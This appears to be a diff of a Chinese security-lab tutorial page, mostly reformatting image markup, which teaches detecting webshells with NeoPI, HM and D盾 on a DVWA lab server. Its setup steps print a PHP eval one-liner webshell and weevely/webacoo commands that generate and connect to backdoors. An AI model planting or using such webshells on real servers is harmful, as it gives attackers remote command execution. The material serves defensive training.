@@ -39,14 +39,12 @@ NeoPI将对整个文件系统由基层目录开始进行循环扫描，并按照
 </ul>
 <h2 id="实验目标">【实验目标】</h2><p>掌握NeoPI对WebShell进行检测原理和工具基本使用。</p>
 <h2 id="实验步骤">【实验步骤】</h2><h3 id="1生成测试后门">1.生成测试后门</h3><p>（1）打开浏览器输入：http://10.0.0.50访问DVWA网站，该网站文件存储在/var/www/html/DVWA-master/目录下。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-9183e07684ee.webp">
-        <img src="/images/emergency/em-9183e07684ee.webp"
-             alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 1"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1363" height="613"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-9183e07684ee.webp">
+    <img src="/images/emergency/em-9183e07684ee.webp"
+         alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1363" height="613"/>
+</a>
 </p>
 <p>（2）在网站目录下。存在一个shell目录，该目录下存放了黑客留下的webshell一句木马文件yjh.php。内容：</p>
 <div class="highlight"><div class="chroma">
@@ -57,107 +55,87 @@ NeoPI将对整个文件系统由基层目录开始进行循环扫描，并按照
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">&lt;?php @eval($_POST[&#39;cmd&#39;]);?&gt;
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-a6da9a4a5766.webp">
-        <img src="/images/emergency/em-a6da9a4a5766.webp"
-             alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 2"
-             
-             loading="lazy" decoding="async" width="669" height="117"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-a6da9a4a5766.webp">
+    <img src="/images/emergency/em-a6da9a4a5766.webp"
+         alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 2"
+         
+         loading="lazy" decoding="async" width="669" height="117"/>
+</a>
 </p>
 <p>（3）测试黑客留下的webshell后门是否可用，使用中国蚁剑进行测试。cd /root/Desktop/AntSword目录。执行./AntSword启动中国蚁剑。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-155ad2c4a5be.webp">
-        <img src="/images/emergency/em-155ad2c4a5be.webp"
-             alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 3"
-             
-             loading="lazy" decoding="async" width="1440" height="538"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-155ad2c4a5be.webp">
+    <img src="/images/emergency/em-155ad2c4a5be.webp"
+         alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 3"
+         
+         loading="lazy" decoding="async" width="1440" height="538"/>
+</a>
 </p>
 <p>（4）添加shell 为http://10.0.0.50/shell/yjh.php 密码：cmd。保存并验证一句话木马可用。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-7b522ae13e64.webp">
-        <img src="/images/emergency/em-7b522ae13e64.webp"
-             alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 4"
-             
-             loading="lazy" decoding="async" width="943" height="772"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-7b522ae13e64.webp">
+    <img src="/images/emergency/em-7b522ae13e64.webp"
+         alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 4"
+         
+         loading="lazy" decoding="async" width="943" height="772"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-f04507273de9.webp">
-        <img src="/images/emergency/em-f04507273de9.webp"
-             alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 5"
-             
-             loading="lazy" decoding="async" width="1440" height="410"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-f04507273de9.webp">
+    <img src="/images/emergency/em-f04507273de9.webp"
+         alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 5"
+         
+         loading="lazy" decoding="async" width="1440" height="410"/>
+</a>
 </p>
 <p>（5）使用weevely后门生成工具生成一个weevely.php文件，连接密码为cmd。生成到/var/www/html/DVWA-master/shell目录下。执行命令：weevely generate cmd /var/www/html/DVWA-master/shell/weevely.php</p>
 <blockquote>
 <p>generate：创建后门文件
 cmd：连接后门文件使用的密码</p>
 </blockquote>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-d114185b4c3a.webp">
-        <img src="/images/emergency/em-d114185b4c3a.webp"
-             alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 6"
-             
-             loading="lazy" decoding="async" width="1315" height="118"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-d114185b4c3a.webp">
+    <img src="/images/emergency/em-d114185b4c3a.webp"
+         alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 6"
+         
+         loading="lazy" decoding="async" width="1315" height="118"/>
+</a>
 </p>
 <p>（6）测试weevely.php后门文件是否可用。执行命令：weevely http://10.0.0.50/shell/weevely.php cmd 连接后，执行ifconfig命令，如果显示网卡信息说明后门程序可用。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-3d58ec30a158.webp">
-        <img src="/images/emergency/em-3d58ec30a158.webp"
-             alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 7"
-             
-             loading="lazy" decoding="async" width="1018" height="879"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-3d58ec30a158.webp">
+    <img src="/images/emergency/em-3d58ec30a158.webp"
+         alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 7"
+         
+         loading="lazy" decoding="async" width="1018" height="879"/>
+</a>
 </p>
 <p>（7）查看weevely.php文件，文件内容是经过代码混淆加密后的不可直接阅读文件。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-98fe6be34a7b.webp">
-        <img src="/images/emergency/em-98fe6be34a7b.webp"
-             alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 8"
-             
-             loading="lazy" decoding="async" width="1440" height="490"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-98fe6be34a7b.webp">
+    <img src="/images/emergency/em-98fe6be34a7b.webp"
+         alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 8"
+         
+         loading="lazy" decoding="async" width="1440" height="490"/>
+</a>
 </p>
 <p>（8）使用webacoo生成一个后门文件为webacoo.php文件，并保存至/var/www/html/DVWA-master/shell目录下。执行命令：webacoo –g –o /var/www/html/DVWA-master/shell/webacoo.php 参数-g 创建后门文件，-o将文件输出到指定位置。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-ee7d05bd16a8.webp">
-        <img src="/images/emergency/em-ee7d05bd16a8.webp"
-             alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 9"
-             
-             loading="lazy" decoding="async" width="1060" height="256"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-ee7d05bd16a8.webp">
+    <img src="/images/emergency/em-ee7d05bd16a8.webp"
+         alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 9"
+         
+         loading="lazy" decoding="async" width="1060" height="256"/>
+</a>
 </p>
 <p>（9）测试webacoo.php后门文件是否可用。执行命令：webacoo –t –u http://10.0.0.50/shell/webacoo.php 连接后，执行ifconfig命令，如果显示网卡信息说明后门程序可用。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-7edfed6f0845.webp">
-        <img src="/images/emergency/em-7edfed6f0845.webp"
-             alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 10"
-             
-             loading="lazy" decoding="async" width="1083" height="928"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-7edfed6f0845.webp">
+    <img src="/images/emergency/em-7edfed6f0845.webp"
+         alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 10"
+         
+         loading="lazy" decoding="async" width="1083" height="928"/>
+</a>
 </p>
 <p>（10）查看webacoo.php文件，文件内容是经过代码混淆加密后的不可直接阅读文件。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-c892ec9bf11a.webp">
-        <img src="/images/emergency/em-c892ec9bf11a.webp"
-             alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 11"
-             
-             loading="lazy" decoding="async" width="1440" height="234"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-c892ec9bf11a.webp">
+    <img src="/images/emergency/em-c892ec9bf11a.webp"
+         alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 11"
+         
+         loading="lazy" decoding="async" width="1440" height="234"/>
+</a>
 </p>
 <h3 id="2-使用neopi检测webshell">2. 使用Neopi检测webshell</h3><p>（1）进入/opt/NeoPI-master目录。执行命令：./neopi.py –h可查看到neopi的参数帮助信息。所有参数并不是经常使用，有些参数工具未完善。根据安全工程师的经验，经常使用的参数有-a、-c、-A。</p>
 <blockquote>
@@ -167,44 +145,36 @@ cmd：连接后门文件使用的密码</p>
 -l：设置为只运行最长的单词测试
 -i：设置此标志以仅运行重合索引测试。</p>
 </blockquote>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-21815cf1215e.webp">
-        <img src="/images/emergency/em-21815cf1215e.webp"
-             alt="使用 NeoPI 检查 WebShell：2. 使用Neopi检测webshell 配图 12"
-             
-             loading="lazy" decoding="async" width="1128" height="859"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-21815cf1215e.webp">
+    <img src="/images/emergency/em-21815cf1215e.webp"
+         alt="使用 NeoPI 检查 WebShell：2. 使用Neopi检测webshell 配图 12"
+         
+         loading="lazy" decoding="async" width="1128" height="859"/>
+</a>
 </p>
 <p>（2）使用NeoPI工具对/var/www/html/DVWA-master/shell目录进行webshell后门文件扫描。执行命令：./neopi.py –c result.csv –a –A /var/www/html/DVWA-master/shell/</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-b0aeb045a270.webp">
-        <img src="/images/emergency/em-b0aeb045a270.webp"
-             alt="使用 NeoPI 检查 WebShell：2. 使用Neopi检测webshell 配图 13"
-             
-             loading="lazy" decoding="async" width="1027" height="1080"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-b0aeb045a270.webp">
+    <img src="/images/emergency/em-b0aeb045a270.webp"
+         alt="使用 NeoPI 检查 WebShell：2. 使用Neopi检测webshell 配图 13"
+         
+         loading="lazy" decoding="async" width="1027" height="1080"/>
+</a>
 </p>
 <p>（3）通过使用NeoPI工具对shell目录的扫描，发现了weevely.php和webacoo.php两个文件为可疑后门程序。但是通过前面3个测试，在shell目录下存在3个后门程序分别为：yjh.php、weevely.php和webacoo.php。那么最简单yjh.php文件在NeoPI工具扫描时却没有发现。
 （4）使用HM工具对shell目录进行扫描，结果发现yjh.php文件，其他的两个文件却没有发现。执行命令：./hm scan /var/www/html/DVWA-master/shell 。然后执行：cat result.csv文件。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-8ee51a8b5320.webp">
-        <img src="/images/emergency/em-8ee51a8b5320.webp"
-             alt="使用 NeoPI 检查 WebShell：2. 使用Neopi检测webshell 配图 14"
-             
-             loading="lazy" decoding="async" width="1440" height="928"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-8ee51a8b5320.webp">
+    <img src="/images/emergency/em-8ee51a8b5320.webp"
+         alt="使用 NeoPI 检查 WebShell：2. 使用Neopi检测webshell 配图 14"
+         
+         loading="lazy" decoding="async" width="1440" height="928"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-877fbaf8fcd0.webp">
-        <img src="/images/emergency/em-877fbaf8fcd0.webp"
-             alt="使用 NeoPI 检查 WebShell：2. 使用Neopi检测webshell 配图 15"
-             
-             loading="lazy" decoding="async" width="937" height="138"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-877fbaf8fcd0.webp">
+    <img src="/images/emergency/em-877fbaf8fcd0.webp"
+         alt="使用 NeoPI 检查 WebShell：2. 使用Neopi检测webshell 配图 15"
+         
+         loading="lazy" decoding="async" width="937" height="138"/>
+</a>
 </p>
 <p>（5）NeoPi的检测重心在于识别混淆代码，它常常在识别模糊代码或者混淆编排的木马方面表现良好，但是也依赖于检测阈值的选取。同时，NeoPi的检测机制对未经模糊处理的代码检测能力较弱。在实际工作中，多种工具要结合使用。</p>
 <h2 id="实验结果">【实验结果】</h2><p>NeoPI工具可以检测经过代码混淆后的webshell后门程序。但针对明文功能简单的一句话木马的检测能力很弱，甚至不能检出。所以依靠统计学的后门检测和依靠特征库的后门检测程序也结合使用。</p>
@@ -332,84 +302,68 @@ sudo yum install vim</li>
 下载64位河马，保证未安装linux主机可正常访问互联网，执行wget -O /opt/hm-linux.tgz <a href="https://dl.shellpub.com/hm/latest/hm-linux-amd64.tgz?version=1.8.1"target="_blank" rel="noopener noreferrer">https://dl.shellpub.com/hm/latest/hm-linux-amd64.tgz?version=1.8.1</a>命令进行下载很程序。</p>
 <p>以上命令是通过wget下载河马软件包，-O参数是指定下载软件存放的位置和文件名称。
 （2）本实验平台，默认不链接互联网，河马WebShell查杀软件已预置到实验环境中。右键实验拓扑中Kali服务器，进入【控制台】，右击桌面空白处，在弹出的菜单中选择【Open Terminal Here】,进入终端命令行。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-6beac2af503f.webp">
-        <img src="/images/emergency/em-6beac2af503f.webp"
-             alt="使用河马检查 WebShell：1. 安装配置河马（本实验已内置，无需安装） 配图 1"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="326" height="584"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-6beac2af503f.webp">
+    <img src="/images/emergency/em-6beac2af503f.webp"
+         alt="使用河马检查 WebShell：1. 安装配置河马（本实验已内置，无需安装） 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="326" height="584"/>
+</a>
 </p>
 <p>（3）然后进入/opt目录，通过ls命令查看目录的文件和目录。可查看opt目录下的河马软件（hm-linux.tgz）。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-6a8456aed3af.webp">
-        <img src="/images/emergency/em-6a8456aed3af.webp"
-             alt="使用河马检查 WebShell：1. 安装配置河马（本实验已内置，无需安装） 配图 2"
-             
-             loading="lazy" decoding="async" width="859" height="304"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-6a8456aed3af.webp">
+    <img src="/images/emergency/em-6a8456aed3af.webp"
+         alt="使用河马检查 WebShell：1. 安装配置河马（本实验已内置，无需安装） 配图 2"
+         
+         loading="lazy" decoding="async" width="859" height="304"/>
+</a>
 </p>
 <p>（4）解压hm-linux.tgz文件。在/opt目录下创建一个名为【HM】的目录，将河马工具解压到HM目录下。
 mkdir HM
 tar –xvf hm-linux.tgz –C /opt/HM</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-7410e3440ccc.webp">
-        <img src="/images/emergency/em-7410e3440ccc.webp"
-             alt="使用河马检查 WebShell：1. 安装配置河马（本实验已内置，无需安装） 配图 3"
-             
-             loading="lazy" decoding="async" width="802" height="532"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-7410e3440ccc.webp">
+    <img src="/images/emergency/em-7410e3440ccc.webp"
+         alt="使用河马检查 WebShell：1. 安装配置河马（本实验已内置，无需安装） 配图 3"
+         
+         loading="lazy" decoding="async" width="802" height="532"/>
+</a>
 </p>
 <h3 id="2-检查预置木马">2. 检查预置木马</h3><p>（1）重新打开一个终端命令行，输入firefox命令打开Firefox浏览器，输入http://10.0.0.50/index.php。网站存放在/var/www/html/DVWA-master目录下。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-5f4cf3c8a5d2.webp">
-        <img src="/images/emergency/em-5f4cf3c8a5d2.webp"
-             alt="使用河马检查 WebShell：2. 检查预置木马 配图 4"
-             
-             loading="lazy" decoding="async" width="1440" height="476"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-5f4cf3c8a5d2.webp">
+    <img src="/images/emergency/em-5f4cf3c8a5d2.webp"
+         alt="使用河马检查 WebShell：2. 检查预置木马 配图 4"
+         
+         loading="lazy" decoding="async" width="1440" height="476"/>
+</a>
 </p>
 <p>（2）已在index.php的文件中预置了一句话木马，使用中国蚁剑连接测试。右键桌面空白处，单击【Open Terminal Here】打开终端命令行，进入/Desktop/AntSword/目录。使用./AntSword运行蚁剑软件。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-6a0d24fdfbfc.webp">
-        <img src="/images/emergency/em-6a0d24fdfbfc.webp"
-             alt="使用河马检查 WebShell：2. 检查预置木马 配图 5"
-             
-             loading="lazy" decoding="async" width="1135" height="427"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-6a0d24fdfbfc.webp">
+    <img src="/images/emergency/em-6a0d24fdfbfc.webp"
+         alt="使用河马检查 WebShell：2. 检查预置木马 配图 5"
+         
+         loading="lazy" decoding="async" width="1135" height="427"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-f3db94a9efdc.webp">
-        <img src="/images/emergency/em-f3db94a9efdc.webp"
-             alt="使用河马检查 WebShell：2. 检查预置木马 配图 6"
-             
-             loading="lazy" decoding="async" width="1440" height="314"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-f3db94a9efdc.webp">
+    <img src="/images/emergency/em-f3db94a9efdc.webp"
+         alt="使用河马检查 WebShell：2. 检查预置木马 配图 6"
+         
+         loading="lazy" decoding="async" width="1440" height="314"/>
+</a>
 </p>
 <p>（3）右键蚁剑空白处，单击【Add】按钮。然后双击URL，进入到服务的文件列表界面，说明此时一句话已植入成功。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-f6c271db6c3f.webp">
-        <img src="/images/emergency/em-f6c271db6c3f.webp"
-             alt="使用河马检查 WebShell：2. 检查预置木马 配图 7"
-             
-             loading="lazy" decoding="async" width="933" height="766"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-f6c271db6c3f.webp">
+    <img src="/images/emergency/em-f6c271db6c3f.webp"
+         alt="使用河马检查 WebShell：2. 检查预置木马 配图 7"
+         
+         loading="lazy" decoding="async" width="933" height="766"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-d61112982abe.webp">
-        <img src="/images/emergency/em-d61112982abe.webp"
-             alt="使用河马检查 WebShell：2. 检查预置木马 配图 8"
-             
-             loading="lazy" decoding="async" width="1440" height="1076"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-d61112982abe.webp">
+    <img src="/images/emergency/em-d61112982abe.webp"
+         alt="使用河马检查 WebShell：2. 检查预置木马 配图 8"
+         
+         loading="lazy" decoding="async" width="1440" height="1076"/>
+</a>
 </p>
 <h3 id="3-检查并查杀webshell">3. 检查并查杀webshell</h3><p>（1）河马工具的使用参数：deepscan、scan、update、version。可以使用./hm –h查看。</p>
 <blockquote>
@@ -423,103 +377,83 @@ version：查看软件的版本</p>
 <p>BLACK：后门。
 SUSPIOUS：疑似后门。</p>
 </blockquote>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-a0b59ecbe3de.webp">
-        <img src="/images/emergency/em-a0b59ecbe3de.webp"
-             alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 9"
-             
-             loading="lazy" decoding="async" width="1440" height="836"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-a0b59ecbe3de.webp">
+    <img src="/images/emergency/em-a0b59ecbe3de.webp"
+         alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 9"
+         
+         loading="lazy" decoding="async" width="1440" height="836"/>
+</a>
 </p>
 <p>（3）查看查杀结果，查杀结果与河马工具在同一个目录，文件名为result.csv文件，该文件会随着每次查杀结束生成替换原来的result.csv文件。可以看到河马工具判断为【php一句话后门，建议清理】。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-b7479576e5f6.webp">
-        <img src="/images/emergency/em-b7479576e5f6.webp"
-             alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 10"
-             
-             loading="lazy" decoding="async" width="931" height="145"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-b7479576e5f6.webp">
+    <img src="/images/emergency/em-b7479576e5f6.webp"
+         alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 10"
+         
+         loading="lazy" decoding="async" width="931" height="145"/>
+</a>
 </p>
 <p>（4）使用河马工具对一句话木马目录进行常规查杀。执行命令：./hm scan /var/www/html/DVWA-master/</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-be77df36255d.webp">
-        <img src="/images/emergency/em-be77df36255d.webp"
-             alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 11"
-             
-             loading="lazy" decoding="async" width="1440" height="753"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-be77df36255d.webp">
+    <img src="/images/emergency/em-be77df36255d.webp"
+         alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 11"
+         
+         loading="lazy" decoding="async" width="1440" height="753"/>
+</a>
 </p>
 <p>（5）使用河马工具【深度扫描】模式进行查杀，使用deepscan参数。此步骤需要连接互联网，扫描速度会变慢，扫描速度取决网络速度。如没连接互联网河马工具会执行常规扫描，并报未连接互联网提示。
 命令：./hm deepscan /var/www/html/DVWA-master/</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-1b1133e160d1.webp">
-        <img src="/images/emergency/em-1b1133e160d1.webp"
-             alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 12"
-             
-             loading="lazy" decoding="async" width="1440" height="763"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-1b1133e160d1.webp">
+    <img src="/images/emergency/em-1b1133e160d1.webp"
+         alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 12"
+         
+         loading="lazy" decoding="async" width="1440" height="763"/>
+</a>
 </p>
 <p>（6）查看扫描结果，由于未连接互联网，5个可疑文件未确定是否为恶意文件，所以在结果中未体现。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-946e521943a5.webp">
-        <img src="/images/emergency/em-946e521943a5.webp"
-             alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 13"
-             
-             loading="lazy" decoding="async" width="856" height="178"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-946e521943a5.webp">
+    <img src="/images/emergency/em-946e521943a5.webp"
+         alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 13"
+         
+         loading="lazy" decoding="async" width="856" height="178"/>
+</a>
 </p>
 <p>（7）此时查看2.php文件删除恶意代码即可。执行rm /var/www/html/DVWA-master/2.php删除文件即可。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-df55a2ff6bf1.webp">
-        <img src="/images/emergency/em-df55a2ff6bf1.webp"
-             alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 14"
-             
-             loading="lazy" decoding="async" width="598" height="111"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-df55a2ff6bf1.webp">
+    <img src="/images/emergency/em-df55a2ff6bf1.webp"
+         alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 14"
+         
+         loading="lazy" decoding="async" width="598" height="111"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-8e12f3ca383c.webp">
-        <img src="/images/emergency/em-8e12f3ca383c.webp"
-             alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 15"
-             
-             loading="lazy" decoding="async" width="562" height="103"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-8e12f3ca383c.webp">
+    <img src="/images/emergency/em-8e12f3ca383c.webp"
+         alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 15"
+         
+         loading="lazy" decoding="async" width="562" height="103"/>
+</a>
 </p>
 <p>（8）删除index.php文件中的一句话木马恶意代码，保存文件。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-15201ef1d8fe.webp">
-        <img src="/images/emergency/em-15201ef1d8fe.webp"
-             alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 16"
-             
-             loading="lazy" decoding="async" width="1090" height="301"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-15201ef1d8fe.webp">
+    <img src="/images/emergency/em-15201ef1d8fe.webp"
+         alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 16"
+         
+         loading="lazy" decoding="async" width="1090" height="301"/>
+</a>
 </p>
 <p>（9）然后再使用河马工具对/var/www/DVWA-master/目录进行查杀。查看result.csv文件，已无确定恶意文件。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-932bced6cee3.webp">
-        <img src="/images/emergency/em-932bced6cee3.webp"
-             alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 17"
-             
-             loading="lazy" decoding="async" width="1440" height="798"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-932bced6cee3.webp">
+    <img src="/images/emergency/em-932bced6cee3.webp"
+         alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 17"
+         
+         loading="lazy" decoding="async" width="1440" height="798"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-6db26334f05b.webp">
-        <img src="/images/emergency/em-6db26334f05b.webp"
-             alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 18"
-             
-             loading="lazy" decoding="async" width="496" height="100"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-6db26334f05b.webp">
+    <img src="/images/emergency/em-6db26334f05b.webp"
+         alt="使用河马检查 WebShell：3. 检查并查杀webshell 配图 18"
+         
+         loading="lazy" decoding="async" width="496" height="100"/>
+</a>
 </p>
 <p>（10）如河马工具可以连接互联网，通过云确定疑似文件是否为恶意文件，并在result.csv文件结果显示。</p>
 <p>此时使用河马工具对webshell木马文件查杀实验结束。如想继续测试河马工具可使用桌面【webshell】目录内容的木马文件（有部分已经经过加密混淆）。（仅供参考使用）。</p>
@@ -561,407 +495,325 @@ WebShell是一种恶意程序，通常以木马程序的形式存在于网站服
 </ul>
 <h2 id="实验目标">【实验目标】</h2><p>掌握使用D盾工具对WebShell查杀和辅助功能使用</p>
 <h2 id="实验步骤">【实验步骤】</h2><h3 id="1-安装配置d盾">1. 安装、配置D盾</h3><p>（1）右键实验拓扑中Windows服务器，进入【控制台】，双击桌面【实验工具】文件中的【WebShellKill.exe】文件。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-3252f04f5cd6.webp">
-        <img src="/images/emergency/em-3252f04f5cd6.webp"
-             alt="使用 D 盾检查 WebShell：1. 安装、配置D盾 配图 1"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1440" height="475"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-3252f04f5cd6.webp">
+    <img src="/images/emergency/em-3252f04f5cd6.webp"
+         alt="使用 D 盾检查 WebShell：1. 安装、配置D盾 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1440" height="475"/>
+</a>
 </p>
 <p>（2）单击【自定义扫描】选项，可以有针对性的对目录扫描。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-95d7dbefdcb1.webp">
-        <img src="/images/emergency/em-95d7dbefdcb1.webp"
-             alt="使用 D 盾检查 WebShell：1. 安装、配置D盾 配图 2"
-             
-             loading="lazy" decoding="async" width="1440" height="1098"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-95d7dbefdcb1.webp">
+    <img src="/images/emergency/em-95d7dbefdcb1.webp"
+         alt="使用 D 盾检查 WebShell：1. 安装、配置D盾 配图 2"
+         
+         loading="lazy" decoding="async" width="1440" height="1098"/>
+</a>
 </p>
 <p>（3）选择要扫描的主目录，扫描【510cms】目录。单击【确定】，开始扫描。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-42ec10ec2fc8.webp">
-        <img src="/images/emergency/em-42ec10ec2fc8.webp"
-             alt="使用 D 盾检查 WebShell：1. 安装、配置D盾 配图 3"
-             
-             loading="lazy" decoding="async" width="643" height="754"/>
-    </a>
-</div>
